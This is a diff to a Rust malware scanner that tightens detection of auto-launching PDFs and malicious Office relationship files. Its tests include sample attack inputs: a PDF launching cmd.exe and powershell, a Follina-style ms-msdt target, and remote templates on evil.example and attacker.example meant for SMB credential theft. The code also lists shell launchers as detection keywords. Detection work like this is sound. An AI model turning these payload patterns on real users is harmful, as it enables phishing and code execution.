@@ -93,18 +93,18 @@ pub fn inspect_pdf_bytes(bytes: &[u8]) -> Option<ScanVerdict> {
         return None;
     }
 
-    let has_auto = contains_ascii_ci(bytes, b"/openaction") || contains_ascii_ci(bytes, b"/aa");
+    let has_auto = contains_pdf_name(bytes, b"/openaction") || contains_pdf_name(bytes, b"/aa");
     if !has_auto {
         return None;
     }
 
     // 1. Auto-triggered OS command launch (`/OpenAction` + `/Launch`).
-    if contains_ascii_ci(bytes, b"/launch")
+    if contains_pdf_name(bytes, b"/launch")
         && (contains_ascii_ci(bytes, b"cmd.exe")
             || contains_ascii_ci(bytes, b"powershell")
             || contains_ascii_ci(bytes, b"mshta")
             || contains_ascii_ci(bytes, b"wscript")
-            || contains_ascii_ci(bytes, b"/win"))
+            || contains_pdf_name(bytes, b"/win"))
     {
         return Some(ScanVerdict::Malicious {
             threat_name: "Phish.PDF.AutoLaunchAction".to_string(),
@@ -117,7 +117,7 @@ pub fn inspect_pdf_bytes(bytes: &[u8]) -> Option<ScanVerdict> {
     }
 
     // 2. Auto-triggered JavaScript with active exploit/dropper APIs.
-    let has_js = contains_ascii_ci(bytes, b"/javascript") || contains_ascii_ci(bytes, b"/js");
+    let has_js = contains_pdf_name(bytes, b"/javascript") || contains_pdf_name(bytes, b"/js");
     if has_js
         && (contains_ascii_ci(bytes, b"exportdataobject")
             || contains_ascii_ci(bytes, b"app.launchurl")
@@ -206,26 +206,47 @@ pub fn inspect_ooxml_member(member_path: &str, bytes: &[u8]) -> Option<ScanVerdi
     }
 
     if lower.ends_with(".rels") && bytes.len() <= 512 * 1024 {
-        let has_external = contains_ascii_ci(bytes, b"targetmode=\"external\"");
-        if has_external {
-            // Follina (`ms-msdt:`) or external remote template / OLE object loading over HTTP/SMB.
-            let is_msdt = contains_ascii_ci(bytes, b"ms-msdt:");
-            let is_template_or_ole = contains_ascii_ci(bytes, b"attachedtemplate")
-                || contains_ascii_ci(bytes, b"oleobject")
-                || contains_ascii_ci(bytes, b"/frame");
-            let has_remote_target = contains_ascii_ci(bytes, b"target=\"http://")
-                || contains_ascii_ci(bytes, b"target=\"https://")
-                || contains_ascii_ci(bytes, b"target=\"file://")
-                || contains_ascii_ci(bytes, b"target=\"\\\\");
+        let xml = String::from_utf8_lossy(bytes);
+        for tag in iter_relationship_tags(&xml) {
+            let Some(target_mode) = extract_xml_attr(tag, "TargetMode") else {
+                continue;
+            };
+            if !target_mode.trim().eq_ignore_ascii_case("external") {
+                continue;
+            }
+            let Some(target) = extract_xml_attr(tag, "Target") else {
+                continue;
+            };
+            let target_trimmed = target.trim();
+            if target_trimmed.to_ascii_lowercase().contains("ms-msdt:") {
+                return Some(ScanVerdict::Malicious {
+                    threat_name: "Phish.Office.ExternalTemplateInjection".to_string(),
+                    severity: ThreatSeverity::High,
+                    source: DetectionSource::Heuristic {
+                        score: 95,
+                        reasons: vec![format!(
+                            "OOXML relationship ({member_path}) invokes dangerous ms-msdt protocol handler"
+                        )],
+                    },
+                });
+            }
 
-            if is_msdt || (is_template_or_ole && has_remote_target) {
+            let Some(rel_type) = extract_xml_attr(tag, "Type") else {
+                continue;
+            };
+            let rel_type_lower = rel_type.trim().to_ascii_lowercase();
+            let is_template_or_ole = rel_type_lower.ends_with("/attachedtemplate")
+                || rel_type_lower.ends_with("/oleobject")
+                || rel_type_lower.ends_with("/frame");
+
+            if is_template_or_ole && is_suspicious_remote_office_target(target_trimmed) {
                 return Some(ScanVerdict::Malicious {
                     threat_name: "Phish.Office.ExternalTemplateInjection".to_string(),
                     severity: ThreatSeverity::High,
                     source: DetectionSource::Heuristic {
                         score: 90,
                         reasons: vec![format!(
-                            "OOXML relationship ({member_path}) loads external remote template or protocol handler"
+                            "OOXML relationship ({member_path}) loads external remote template or OLE target"
                         )],
                     },
                 });
@@ -234,6 +255,221 @@ pub fn inspect_ooxml_member(member_path: &str, bytes: &[u8]) -> Option<ScanVerdi
     }
 
     None
+}
+
+/// Checks whether `bytes` contains a PDF name token (e.g. `b"/aa"`, `b"/js"`, `b"/openaction"`)
+/// followed by a valid PDF delimiter/whitespace so URLs like `/js/app.js` or `/aa/` do not false-match.
+fn contains_pdf_name(haystack: &[u8], needle_lower: &[u8]) -> bool {
+    if needle_lower.is_empty() || haystack.len() < needle_lower.len() {
+        return false;
+    }
+    for (idx, window) in haystack.windows(needle_lower.len()).enumerate() {
+        if !window.eq_ignore_ascii_case(needle_lower) {
+            continue;
+        }
+        // Preceding byte must not be an ASCII identifier character (avoids matching `foo/aa`).
+        if idx > 0 {
+            let prev = haystack[idx - 1];
+            if prev.is_ascii_alphanumeric() || prev == b'_' || prev == b'-' || prev == b'.' {
+                continue;
+            }
+        }
+        // Following byte must be EOF or a PDF name terminator (whitespace or PDF delimiter,
+        // deliberately excluding `/` so URL path segments like `/js/app.js` do not match).
+        let next = haystack.get(idx + needle_lower.len()).copied();
+        let valid_after = match next {
+            None => true,
+            Some(b) => {
+                b.is_ascii_whitespace()
+                    || matches!(b, b'<' | b'>' | b'[' | b']' | b'(' | b')' | b'%' | b'\0')
+            }
+        };
+        if valid_after {
+            return true;
+        }
+    }
+    false
+}
+
+/// Yields the inner attribute slice of each `<Relationship ...>` XML tag in `xml`.
+fn iter_relationship_tags(xml: &str) -> Vec<&str> {
+    let mut tags = Vec::new();
+    let bytes = xml.as_bytes();
+    let mut i = 0usize;
+    while i + 13 < bytes.len() {
+        if bytes[i] == b'<'
+            && bytes
+                .get(i + 1..i + 13)
+                .is_some_and(|s| s.eq_ignore_ascii_case(b"relationship"))
+            && bytes
+                .get(i + 13)
+                .is_some_and(|&b| b.is_ascii_whitespace() || b == b'/' || b == b'>')
+        {
+            let start = i + 13;
+            let mut j = start;
+            let mut quote: Option<u8> = None;
+            while j < bytes.len() {
+                let b = bytes[j];
+                match quote {
+                    Some(q) if b == q => quote = None,
+                    Some(_) => {}
+                    None if b == b'"' || b == b'\'' => quote = Some(b),
+                    None if b == b'>' => {
+                        if let Some(slice) = xml.get(start..j) {
+                            tags.push(slice);
+                        }
+                        i = j + 1;
+                        break;
+                    }
+                    None => {}
+                }
+                j += 1;
+            }
+            if j >= bytes.len() {
+                break;
+            }
+        } else {
+            i += 1;
+        }
+    }
+    tags
+}
+
+/// Extracts an XML attribute value (case-insensitive name) from a `<Relationship ...>` attribute slice.
+fn extract_xml_attr<'a>(attrs: &'a str, name: &str) -> Option<&'a str> {
+    let bytes = attrs.as_bytes();
+    let name_bytes = name.as_bytes();
+    let mut i = 0usize;
+    while i < bytes.len() {
+        while i < bytes.len() && (bytes[i].is_ascii_whitespace() || bytes[i] == b'/') {
+            i += 1;
+        }
+        let key_start = i;
+        while i < bytes.len()
+            && !bytes[i].is_ascii_whitespace()
+            && bytes[i] != b'='
+            && bytes[i] != b'/'
+            && bytes[i] != b'>'
+        {
+            i += 1;
+        }
+        let key = &bytes[key_start..i];
+        while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+            i += 1;
+        }
+        if i >= bytes.len() || bytes[i] != b'=' {
+            continue;
+        }
+        i += 1;
+        while i < bytes.len() && bytes[i].is_ascii_whitespace() {
+            i += 1;
+        }
+        if i >= bytes.len() {
+            break;
+        }
+        let quote = bytes[i];
+        if quote != b'"' && quote != b'\'' {
+            while i < bytes.len() && !bytes[i].is_ascii_whitespace() {
+                i += 1;
+            }
+            continue;
+        }
+        i += 1;
+        let val_start = i;
+        while i < bytes.len() && bytes[i] != quote {
+            i += 1;
+        }
+        let val_end = i;
+        if i < bytes.len() {
+            i += 1;
+        }
+        if key.eq_ignore_ascii_case(name_bytes) {
+            return attrs.get(val_start..val_end);
+        }
+    }
+    None
+}
+
+/// Returns `true` only when an OOXML external template/OLE `Target` points to an untrusted
+/// remote network location (`http(s)://` on a non-Microsoft/non-schema host, SMB UNC `\\host\`,
+/// or network `file://host/...`). Local Word template paths (`file:///C:\...\Normal.dotm`)
+/// and official Microsoft Office template domains return `false` to prevent false positives.
+fn is_suspicious_remote_office_target(target: &str) -> bool {
+    let trimmed = target.trim();
+    let lower = trimmed.to_ascii_lowercase();
+
+    // Direct SMB / UNC path (e.g. `\\attacker\share\template.dotm`).
+    if trimmed.starts_with(r"\\") {
+        let rest = trimmed.trim_start_matches('\\');
+        let host = rest.split(['\\', '/']).next().unwrap_or("");
+        return !host.is_empty() && !host.eq_ignore_ascii_case("localhost") && host != "127.0.0.1";
+    }
+
+    // `file://` URI: local paths like `file:///C:\Users\...\Normal.dotm` or `file://localhost/...`
+    // are standard Microsoft Word local template links and must never be flagged.
+    // Only remote UNC/network hosts (`file://attacker/share/...` or `file:////attacker/...`) qualify.
+    if let Some(rest) = lower.strip_prefix("file://") {
+        if let Some(unc) = rest.strip_prefix("//") {
+            let host = unc.split(['/', '\\']).next().unwrap_or("");
+            return !host.is_empty()
+                && !host.eq_ignore_ascii_case("localhost")
+                && host != "127.0.0.1";
+        }
+        // Triple-slash (`file:///C:/...` or `file:///Users/...`) is always a local path.
+        if rest.starts_with('/') {
+            return false;
+        }
+        let host = rest.split(['/', '\\']).next().unwrap_or("");
+        // Treat bare drive-letter forms (`file://c:/...`) and localhost as local.
+        if host.is_empty()
+            || host.eq_ignore_ascii_case("localhost")
+            || host == "127.0.0.1"
+            || (host.len() == 2
+                && host.as_bytes()[0].is_ascii_alphabetic()
+                && host.as_bytes()[1] == b':')
+        {
+            return false;
+        }
+        return true;
+    }
+
+    // HTTP/HTTPS remote template/OLE fetch: exclude official Office / OpenXML schema & gallery hosts.
+    let authority = lower
+        .strip_prefix("http://")
+        .or_else(|| lower.strip_prefix("https://"));
+    let Some(rest) = authority else {
+        return false;
+    };
+    let host_port = rest.split(['/', '?', '#']).next().unwrap_or("");
+    let host = host_port
+        .rsplit('@')
+        .next()
+        .unwrap_or(host_port)
+        .split(':')
+        .next()
+        .unwrap_or("");
+    if host.is_empty() || host == "localhost" || host == "127.0.0.1" {
+        return false;
+    }
+
+    const TRUSTED_OFFICE_HOSTS: &[&str] = &[
+        "schemas.openxmlformats.org",
+        "schemas.microsoft.com",
+        "templates.office.com",
+        "office.microsoft.com",
+        "office365.com",
+        "office.com",
+        "microsoft.com",
+        "live.com",
+        "sharepoint.com",
+        "purl.org",
+        "w3.org",
+    ];
+    let is_trusted_host = TRUSTED_OFFICE_HOSTS
+        .iter()
+        .any(|&domain| host == domain || host.ends_with(&format!(".{domain}")));
+
+    !is_trusted_host
 }
 
 /// Zero-copy, bounded ISO 9660 image inspector invoking `on_member(display_path, slice)`
@@ -949,6 +1185,10 @@ mod tests {
         let benign = b"%PDF-1.7\n1 0 obj<< /Type /Catalog /Pages 2 0 R >>endobj\n%%EOF";
         assert!(inspect_pdf_bytes(benign).is_none());
 
+        // Benign PDF containing URL paths like `/aa/` and `/js/` must not false-positive.
+        let benign_urls = b"%PDF-1.7\n(https://example.com/aa/page) (https://example.com/js/app.launchurl/help)\n%%EOF";
+        assert!(inspect_pdf_bytes(benign_urls).is_none());
+
         let malicious = b"%PDF-1.7\n<< /OpenAction << /S /Launch /Win << /F (cmd.exe) /P (/c powershell) >> >> >>";
         let verdict = inspect_pdf_bytes(malicious).expect("malicious PDF detected");
         assert!(matches!(verdict, ScanVerdict::Malicious { .. }));
@@ -967,11 +1207,41 @@ mod tests {
             Some(ScanVerdict::Malicious { .. })
         ));
 
+        // Real phishing remote template -> Malicious.
         let rels = br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://evil.example/payload.dotm" TargetMode="External"/></Relationships>"#;
         assert!(matches!(
             inspect_ooxml_member("word/_rels/document.xml.rels", rels),
             Some(ScanVerdict::Malicious { .. })
         ));
+
+        // Real Follina ms-msdt -> Malicious.
+        let follina = br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/oleObject" Target="mhtml:http://evil.example/a.html!x-usc:ms-msdt:/id PCWDiagnostic" TargetMode="External"/></Relationships>"#;
+        assert!(matches!(
+            inspect_ooxml_member("word/_rels/document.xml.rels", follina),
+            Some(ScanVerdict::Malicious { .. })
+        ));
+
+        // Real SMB remote template (NTLM theft) -> Malicious.
+        let smb_rels = br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="file://attacker.example/share/evil.dotm" TargetMode="External"/></Relationships>"#;
+        assert!(matches!(
+            inspect_ooxml_member("word/_rels/settings.xml.rels", smb_rels),
+            Some(ScanVerdict::Malicious { .. })
+        ));
+
+        // Regression (v1.11.1): Legitimate Microsoft Word local template (`file:///C:\...\Normal.dotm`) -> Clean!
+        let local_tpl = br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="file:///C:\Users\Teacher\AppData\Roaming\Microsoft\Templates\Normal.dotm" TargetMode="External"/></Relationships>"#;
+        assert!(inspect_ooxml_member("word/_rels/settings.xml.rels", local_tpl).is_none());
+
+        // Regression (v1.11.1): Legitimate Office template mixing an external https hyperlink with a separate internal oleObject -> Clean!
+        let mixed_rels = br#"<Relationships>
+            <Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/hyperlink" Target="https://example.org/docs" TargetMode="External"/>
+            <Relationship Id="rId2" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/oleObject" Target="embeddings/oleObject1.bin"/>
+        </Relationships>"#;
+        assert!(inspect_ooxml_member("word/_rels/document.xml.rels", mixed_rels).is_none());
+
+        // Regression (v1.11.1): Official Microsoft Office template gallery URL -> Clean!
+        let ms_tpl = br#"<Relationships><Relationship Id="rId1" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" Target="https://templates.office.com/en-us/resume.dotx" TargetMode="External"/></Relationships>"#;
+        assert!(inspect_ooxml_member("word/_rels/settings.xml.rels", ms_tpl).is_none());
     }
 
     #[test]
